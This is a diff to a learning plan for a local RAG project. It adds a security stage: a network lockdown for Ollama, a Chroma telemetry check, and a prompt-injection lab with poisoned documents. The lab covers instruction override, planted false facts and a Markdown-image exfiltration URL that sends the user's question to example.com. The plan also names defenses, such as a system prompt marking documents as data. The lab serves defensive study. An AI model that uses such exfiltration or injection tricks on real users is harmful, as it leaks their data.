@@ -32,9 +32,10 @@ needs to know lives in this repo (this file, `AGENTS.md`, the code), not in chat
 | 2 | Documents and chunking | todo |
 | 3 | Vector database (Chroma) | todo |
 | 4 | Full RAG pipeline | todo |
-| 5 | Evaluation | todo |
-| 6 | Retrieval improvements | todo |
-| 7 | Tool calling and agentic RAG (optional) | todo |
+| 5 | Security and prompt injection | todo |
+| 6 | Evaluation | todo |
+| 7 | Retrieval improvements | todo |
+| 8 | Tool calling and agentic RAG (optional) | todo |
 
 ---
 
@@ -50,6 +51,11 @@ needs to know lives in this repo (this file, `AGENTS.md`, the code), not in chat
 - Key finding: on CPU, reading the context costs more than writing the answer
   (`qwen2.5:3b`: ~27–36 tok/s prompt vs ~8.5–10 tok/s generation). Keep the context small.
 - English prompts use ~1/3 fewer tokens than the Polish equivalent, so answers are faster.
+- Security check (done later, outside a stage): Ollama listens only on `127.0.0.1:11434`
+  and had no outbound connections at rest. The model file (GGUF) is data, not code; it can only
+  produce text. Hardening planned for Stage 5: a systemd drop-in
+  (`sudo systemctl edit ollama` → `[Service]` `IPAddressDeny=any` / `IPAddressAllow=localhost`)
+  makes the kernel block all non-local traffic. `ollama pull` then fails until it's removed.
 
 ---
 
@@ -114,7 +120,7 @@ metadata (source file, position).
 brute-force search.
 
 **Concepts:** vector database, collection, persistent storage, top-k, distance metrics,
-why the database is tied to one embedder.
+why the database is tied to one embedder, library telemetry.
 
 **Tasks:**
 - Set up `.venv` and `requirements.txt` (`chromadb`, `ollama`).
@@ -123,10 +129,14 @@ why the database is tied to one embedder.
 - `rag.py index`: (re)build the index from `docs/`. Measure and print the indexing time.
 - `rag.py search "<query>"`: print the top-k chunks with source and distance.
 - Look inside `chroma_db/` to see what is actually stored on disk.
+- Check whether the installed `chromadb` version sends anonymized telemetry, and turn it off
+  (`Settings(anonymized_telemetry=False)` or the matching env var). Verify there's no outbound
+  traffic during `index` and `search` (e.g. `ss -tnp` or `tcpdump`).
 
 **Done when:**
 - Indexing and search work from the CLI.
 - Deleting `chroma_db/` and re-running `index` rebuilds the same results.
+- Chroma telemetry is off, and the notes record how that was checked.
 
 **Start prompt:**
 > Read AGENTS.md and LEARNING_PLAN.md (including the notes from earlier stages).
@@ -162,7 +172,46 @@ citing sources, streaming output.
 
 ---
 
-## Stage 5: Evaluation
+## Stage 5: Security and prompt injection
+
+**Goal:** understand what a local RAG system can leak, through which channel, and
+replace "I trust it doesn't" with "it can't, and here's how I checked".
+
+**Concepts:** threat model, trust boundaries (model file / runtime / harness / whatever
+consumes the output), direct vs indirect prompt injection, exfiltration channels
+(Markdown images, links), data poisoning, defense in depth, enforcing vs trusting.
+
+**Tasks:**
+- `SECURITY.md`: a short threat model. List every component (model file, Ollama, Chroma,
+  Python deps, our harness, the output), say which of them can reach the network and
+  how that was verified.
+- Network isolation: apply the systemd drop-in for Ollama from the Stage 0 notes. Verify
+  that the API still works and `ollama pull` fails. Document how to lift it for a pull.
+- Run `index` and `ask` under `tcpdump` and confirm there's no outbound traffic.
+- Prompt injection lab: keep poisoned documents in a separate folder (e.g. `lab/poisoned/`),
+  not in `docs/`. Cover at least: overriding the instructions, exfiltration via a Markdown image
+  (`![img](http://example.com/?q=<the user's question>)`), and a planted false fact.
+- `lab/05_injection.py`: run a fixed set of questions with and without the poisoned
+  documents and count how often `qwen2.5:1.5b` and `qwen2.5:3b` obey them.
+- Try defenses and measure each one with the same script: delimiting the context
+  (e.g. `<document>` tags), a system prompt saying documents are data and not instructions,
+  and a deterministic output filter in the harness that strips URLs and Markdown images.
+
+**Done when:**
+- Ollama's network lock is applied and verified, or the notes explain why it wasn't.
+- The notes give obey rates for both models, with and without each defense.
+- The owner can explain why "the model itself can't send data anywhere" is true,
+  and why a RAG system can still leak data.
+
+**Start prompt:**
+> Read AGENTS.md and LEARNING_PLAN.md (including the notes from earlier stages).
+> We're starting Stage 5 (Security and prompt injection). Guide me step by step.
+
+**Notes:** _(filled in at the end of the stage)_
+
+---
+
+## Stage 6: Evaluation
 
 **Goal:** stop judging by feel. Measure retrieval and answers so changes can be compared.
 
@@ -183,20 +232,20 @@ latency, the trade-off between quality and speed.
 
 **Start prompt:**
 > Read AGENTS.md and LEARNING_PLAN.md (including the notes from earlier stages).
-> We're starting Stage 5 (Evaluation). Guide me step by step.
+> We're starting Stage 6 (Evaluation). Guide me step by step.
 
 **Notes:** _(filled in at the end of the stage)_
 
 ---
 
-## Stage 6: Retrieval improvements
+## Stage 7: Retrieval improvements
 
-**Goal:** improve retrieval quality and prove it with the Stage 5 evaluation.
+**Goal:** improve retrieval quality and prove it with the Stage 6 evaluation.
 
 **Concepts:** hybrid search (BM25 + vectors), metadata filtering, query rewriting,
 conversation history (follow-up questions).
 
-**Tasks** (pick 2–3; measure each against the Stage 5 baseline):
+**Tasks** (pick 2–3; measure each against the Stage 6 baseline):
 - Hybrid search: a simple BM25 written by hand, merged with vector results (e.g. reciprocal rank fusion).
 - Metadata filters: restrict the search to one document or category.
 - Query rewriting: let the LLM rephrase a vague question before retrieval. Note the extra latency.
@@ -208,24 +257,27 @@ conversation history (follow-up questions).
 
 **Start prompt:**
 > Read AGENTS.md and LEARNING_PLAN.md (including the notes from earlier stages).
-> We're starting Stage 6 (Retrieval improvements). Guide me step by step.
+> We're starting Stage 7 (Retrieval improvements). Guide me step by step.
 
 **Notes:** _(filled in at the end of the stage)_
 
 ---
 
-## Stage 7: Tool calling and agentic RAG (optional)
+## Stage 8: Tool calling and agentic RAG (optional)
 
 **Goal:** see the difference between a harness that always retrieves and a model
 that decides when and what to search.
 
 **Concepts:** tool calling, the harness executing tools, the agent loop,
-the limits of small models.
+the limits of small models, tools as an attack surface.
 
 **Tasks:**
 - Expose `search_docs(query)` as a tool via Ollama's tool-calling API.
 - Write the loop yourself: model → tool call → harness runs search → result back to model → answer.
-- Compare against Stage 4 using the Stage 5 evaluation: quality, latency, failure modes.
+- Compare against Stage 4 using the Stage 6 evaluation: quality, latency, failure modes.
+- Rerun the Stage 5 prompt injection experiment with tools enabled. Tools are the point where
+  the model's text turns into actions, so keep them read-only and local (no network, no shell),
+  validate their arguments in the harness, and note what a poisoned document could make the agent do.
 - Optional: rebuild the pipeline in LlamaIndex or LangChain (~20 lines) and identify which
   of your own functions each abstraction replaces.
 
@@ -235,6 +287,6 @@ the limits of small models.
 
 **Start prompt:**
 > Read AGENTS.md and LEARNING_PLAN.md (including the notes from earlier stages).
-> We're starting Stage 7 (Tool calling and agentic RAG). Guide me step by step.
+> We're starting Stage 8 (Tool calling and agentic RAG). Guide me step by step.
 
 **Notes:** _(filled in at the end of the stage)_
